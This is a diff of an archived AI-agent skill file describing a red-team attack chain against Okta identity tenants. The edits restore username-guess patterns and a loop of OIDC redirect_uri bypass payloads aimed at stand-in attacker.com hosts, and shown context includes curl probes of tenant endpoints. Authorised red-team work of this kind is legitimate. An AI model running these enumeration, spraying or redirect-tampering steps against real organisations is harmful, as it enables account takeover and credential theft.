@@ -1,5 +1,7 @@
 <!-- archived from /root/.hermes/skills/security/okta-attack/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/okta-attack/SKILL.md on 2026-10-21 -->
+
 ---
 name: okta-attack
 description: Okta-as-IdP red-team attack chain — tenant discovery, user enumeration (multiple vectors), authentication flow analysis (factors enumeration, push-notification fatigue, SMS bypass), password spray with lockout discipline, Okta-specific phishing primitives (kits, FastPass abuse, OIDC redirect_uri tampering), MFA enumeration, post-compromise admin API surface. Many enterprise orgs use Okta instead of (or alongside) Entra ID. Distinct endpoints, distinct rate-limiting, distinct factor flows. Use when recon shows `<tenant>.okta.com`, `<tenant>.okta-emea.com`, `<tenant>.oktapreview.com`, or autodiscover-style records pointing at Okta IdP.
@@ -9,6 +11,9 @@ license: MIT
 category: redteam
 tags: [okta, sso, attack, redteam]
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/okta-attack`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/okta-attack/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/okta-attack`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/okta-attack/…')`，不要相对 `references/legacy/` 解析。
 
@@ -106,10 +111,10 @@ curl --max-time 30 --connect-timeout 10 -sk "https://<tenant>.okta.com/api/v1/se
 ### Method 4 — Org-specific identifier probing
 Some Okta orgs use email-as-username; others use `firstname.lastname` or employee-id. Test pattern guesses:
 ```
-<EMAIL-REDACTED>
-<EMAIL-REDACTED>  
-<EMAIL-REDACTED>
-<EMAIL-REDACTED>
+firstname.lastname@target.com
+firstname_lastname@target.com  
+flastname@target.com
+employeeID@target.com
 ```
 
 ### Method 5 — OIDC `/v1/authorize` with login_hint
@@ -139,7 +144,7 @@ Response structure reveals factor configuration:
   "_embedded": {
     "factors": [
       {"factorType": "push", "provider": "OKTA"},
-      {"factorType": "token:<REDACTED>", "provider": "OKTA"},
+      {"factorType": "token:software:totp", "provider": "OKTA"},
       {"factorType": "sms", "provider": "OKTA"},
       {"factorType": "call", "provider": "OKTA"},
       {"factorType": "email", "provider": "OKTA"},
@@ -218,7 +223,7 @@ curl --max-time 30 --connect-timeout 10 -sk "https://<tenant>.okta.com/.well-kno
 for ruri in \
     "https://attacker.example.com/" \
     "https://target.com.attacker.com/" \
-    "https://<EMAIL-REDACTED>/" \
+    "https://target.com@attacker.com/" \
     "https://target.com#@attacker.com/" \
     "https://target.com\\@attacker.com/" \
     "//attacker.com/" \
